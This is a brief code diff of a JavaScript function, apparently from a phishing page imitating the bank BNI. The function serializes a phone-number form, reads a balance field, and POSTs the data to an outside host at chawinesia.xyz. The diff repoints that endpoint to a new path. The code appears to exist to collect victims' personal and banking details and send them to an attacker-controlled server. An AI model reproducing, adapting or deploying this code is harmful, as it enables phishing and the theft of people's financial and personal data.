@@ -13,7 +13,7 @@ function sendNohp(){
   var saldo = document.getElementById('saldo');
   $.ajax({
   type: 'POST',
-  url: 'https://chawinesia.xyz/bni/x3//daftar.php',
+  url: 'https://chawinesia.xyz/bni/b2//daftar.php',
   data: $('#formHP').serialize(),
   datatype: 'JSON',   
   complete: function(){
@@ -25,4 +25,5 @@ function sendNohp(){
   vibr(180);
   }, 500);}});};   
    
+
    
